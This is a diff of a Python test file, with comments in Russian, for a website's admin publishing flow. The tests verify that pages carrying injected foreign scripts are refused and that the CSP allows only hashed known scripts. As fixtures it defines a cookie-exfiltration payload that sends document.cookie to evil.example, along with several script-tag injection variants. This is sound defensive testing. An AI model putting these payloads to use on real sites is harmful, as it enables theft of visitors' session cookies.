@@ -2,6 +2,10 @@
 from __future__ import annotations
 
 import asyncio
+import base64
+import hashlib
+import json
+import re
 import tempfile
 import unittest
 from pathlib import Path
@@ -12,7 +16,9 @@ from aiohttp.test_utils import TestClient, TestServer
 
 from app.brief_bot import SitePricing
 from app.config import Config
-from app.site_content import KEEP_PUBLICATIONS, SiteContent, SiteStore, code_of, data_block, inject, merge, to_json
+from app import seo
+from app.site_content import (KEEP_PUBLICATIONS, ForeignScript, SiteContent, SiteStore, code_of, data_block, inject, merge,
+                              page_scripts, script_hashes, to_json)
 from app.site_versions import reset, restore
 from app.storage import Storage
 from app.web import create_app
@@ -31,6 +37,26 @@ def page(data: dict, js: str = "draw();", css: str = "body{}") -> str:
             f'<style id="site-css">{css}</style>\n</head>\n<body>\n<div id="site"></div>\n'
             f'<script type="application/json" id="site-data">{to_json(data)}</script>\n'
             f'<script id="site-js">{js}</script>\n</body>\n</html>\n')
+
+
+BOOT = "document.documentElement.dataset.theme='light'"
+EVIL = "fetch('https://evil.example/?c='+document.cookie)"
+FOREIGN = {                      # чужой скрипт, подставленный в страницу того же кода, — разными способами
+    "встроенный": f"<script>{EVIL}</script>",
+    "тип с параметрами": f'<script type="text/javascript; charset=utf-8">{EVIL}</script>',
+    "без пробела": f"<SCRIPT/x>{EVIL}</SCRIPT>",
+    "файлом": '<script src="/brand/evil.js"></script>',
+    "модулем": f'<script type="module">{EVIL}</script>',
+}
+
+
+def sha(code: str) -> str:
+    return "'sha256-" + base64.b64encode(hashlib.sha256(code.encode()).digest()).decode() + "'"
+
+
+def with_boot(text: str, boot: str = BOOT) -> str:
+    """Страница со скриптом темы в шапке, как у site/index.html."""
+    return text.replace("</head>", f"<script>{boot}</script>\n</head>", 1)
 
 
 def edited(data: dict, **changes: object) -> dict:
@@ -92,6 +118,34 @@ class BlocksTest(unittest.TestCase):
         self.assertEqual(data_block(out), changed)
         self.assertEqual(code_of(out), (css, js))                               # код и стили не тронуты
 
+    def test_page_scripts(self) -> None:
+        text = with_boot(page(GIT)).replace("</body>", '<script type="application/ld+json">{"a":1}</script></body>')
+        self.assertEqual([code for _, code in page_scripts(text)], [BOOT, "draw();"])    # блоки данных — не скрипты
+        self.assertEqual(script_hashes(text), [sha(BOOT), sha("draw();")])
+        for name, script in FOREIGN.items():
+            with self.subTest(name):
+                found = page_scripts(text.replace("</body>", script + "</body>"))
+                self.assertEqual(len(found), 3)                                   # браузер это выполнит — и мы видим
+        self.assertNotIn(sha(""), script_hashes(text + FOREIGN["файлом"]))          # скрипт файлом — не по хешу
+
+    def test_real_site_scripts(self) -> None:
+        """Админка собирает те же скрипты, что в файле, а разметка под адрес и язык их не меняет: иначе
+        публикации отклонялись бы, а CSP блокировал бы свои же скрипты."""
+        real = (Path(__file__).resolve().parent.parent / "site" / "index.html").read_text(encoding="utf-8")
+        codes = [code for _, code in page_scripts(real)]
+        self.assertEqual(len(codes), 2)                                           # тема в шапке и код сайта
+        boot = re.search(r"const THEME_BOOT = (.*?);\n", real, re.S)
+        self.assertIsNotNone(boot)
+        parts = re.findall(r'"((?:[^"\\]|\\.)*)"', boot.group(1))
+        self.assertEqual("".join(json.loads(f'"{part}"') for part in parts), codes[0])   # buildDocument кладёт THEME_BOOT
+        self.assertIn("'<script id=\"site-js\">' + JS_TEXT", real)                     # и код сайта — как есть
+        allowed = set(script_hashes(real))
+        meta = seo.read_meta(real)
+        for name in seo.PAGES:
+            for lang in seo.LANGS:
+                with self.subTest(page=name, lang=lang):
+                    self.assertEqual(set(script_hashes(seo.localize_page(real, lang, meta, {}, name))), allowed)
+
     def test_broken_or_missing_data(self) -> None:
         self.assertIsNone(data_block("<!doctype html><p>нет данных</p>"))
         self.assertIsNone(data_block('<script type="application/json" id="site-data">{oops</script>'))
@@ -139,6 +193,36 @@ class LiveCase(unittest.IsolatedAsyncioTestCase):
         self.assertEqual(live.source, "merged")
         self.assertIn('<script id="site-js">draw2();</script>', live.text)    # посетитель получает новый код
         self.assertEqual(live.data["texts"]["heroTitle"], "Сайты за неделю")
+
+    async def test_foreign_script_is_refused(self) -> None:
+        self.file.write_text(with_boot(page(GIT)), encoding="utf-8")
+        admin = with_boot(page(edited(GIT, texts__heroTitle="Сайты за неделю")))
+        for name, script in FOREIGN.items():
+            with self.subTest(name):
+                with self.assertRaises(ForeignScript):
+                    await self.site.publish(admin.replace("</body>", script + "</body>"))
+        with self.assertRaises(ForeignScript):                                    # и подменённый скрипт темы
+            await self.site.publish(with_boot(page(GIT), boot=EVIL))
+        self.assertEqual(await self.store.latest_id(), 0)                         # в базу ничего не попало
+        self.assertEqual(await self.site.publish(admin), (1, True))               # страница из админки — как раньше
+        self.assertEqual((await self.site.page()).scripts, {sha(BOOT), sha("draw();")})
+
+    async def test_old_code_page_scripts_never_reach_site(self) -> None:
+        self.release(GIT)                                                         # админка открыта на прежнем коде
+        number, whole = await self.site.publish(page(GIT, js="draw();").replace("</body>", FOREIGN["встроенный"] + "</body>"))
+        self.assertFalse(whole)                                                   # сохранены только данные
+        live = await self.site.page()
+        self.assertNotIn(EVIL, live.text)
+        self.assertEqual(live.scripts, {sha("draw2();")})
+
+    async def test_csp_comes_from_git_for_stored_page(self) -> None:
+        """Публикация с чужим скриптом, сохранённая до проверки: страница отдаётся, но CSP его не разрешит."""
+        git = self.file.read_bytes()
+        hostile = page(GIT).replace("</body>", FOREIGN["встроенный"] + "</body>")
+        await self.store.add(data=GIT, base=GIT, html=hostile, template_sha=hashlib.sha256(git).hexdigest())
+        live = await self.site.page()
+        self.assertEqual(live.source, "published")
+        self.assertEqual(live.scripts, {sha("draw();")})
 
     async def test_other_server_sees_publication(self) -> None:
         web = SiteContent(self.file, self.store, check_every=3600)            # сервер сайта на другой машине
@@ -236,8 +320,9 @@ class ServerCase(unittest.IsolatedAsyncioTestCase):
         self.file.write_text(page(GIT), encoding="utf-8")
         cfg = Config(bot_token="", admin_chat_ids=(111,), admin_password=PASSWORD, host="127.0.0.1", port=0,
                      site_dir=root / "site", data_dir=root / "data", trust_proxy=False)
-        storage = Storage(await database_for(self))
-        self.client = TestClient(TestServer(create_app(cfg, storage, lambda: None)))
+        db = await database_for(self)
+        storage, self.store, self.alerts = Storage(db), SiteStore(db), []
+        self.client = TestClient(TestServer(create_app(cfg, storage, lambda: None, on_admin_action=self.alerts.append)))
         await self.client.start_server()
         self.addAsyncCleanup(self.client.close)
 
@@ -257,6 +342,27 @@ class ServerCase(unittest.IsolatedAsyncioTestCase):
         self.assertIn("draw2();", body)
         self.assertEqual(data_block(body)["texts"]["heroTitle"], "Сайты за неделю")
         self.assertEqual(data_block(body)["texts"]["badge"], "Новое")
+
+    async def test_foreign_script_is_refused_and_reported(self) -> None:
+        headers = {"Authorization": "Bearer " + quote(PASSWORD)}
+        hostile = page(GIT).replace("</body>", FOREIGN["встроенный"] + "</body>")
+        response = await self.client.post("/api/publish", data=hostile, headers=headers)
+        self.assertEqual(response.status, 400)
+        self.assertIn("скрипт", (await response.json())["error"])
+        self.assertEqual(await self.health(), "git")
+        self.assertEqual(len(self.alerts), 1)
+        self.assertIn("Публикация отклонена", self.alerts[0])
+        self.assertNotIn(EVIL, self.alerts[0])                                    # сам код в чат не уходит
+
+    async def test_stored_foreign_script_is_not_allowed_by_csp(self) -> None:
+        await self.store.add(data=GIT, base=GIT, html=page(GIT).replace("</body>", FOREIGN["встроенный"] + "</body>"),
+                             template_sha=hashlib.sha256(self.file.read_bytes()).hexdigest())
+        response = await self.client.get("/")
+        self.assertIn(EVIL, await response.text())
+        script_src = response.headers["Content-Security-Policy"].split("script-src")[1].split(";")[0]
+        self.assertIn(sha("draw();"), script_src)
+        self.assertNotIn(sha(EVIL), script_src)
+        self.assertNotIn("unsafe-inline", script_src)
 
     async def test_page_without_data_is_refused(self) -> None:
         headers = {"Authorization": "Bearer " + quote(PASSWORD)}
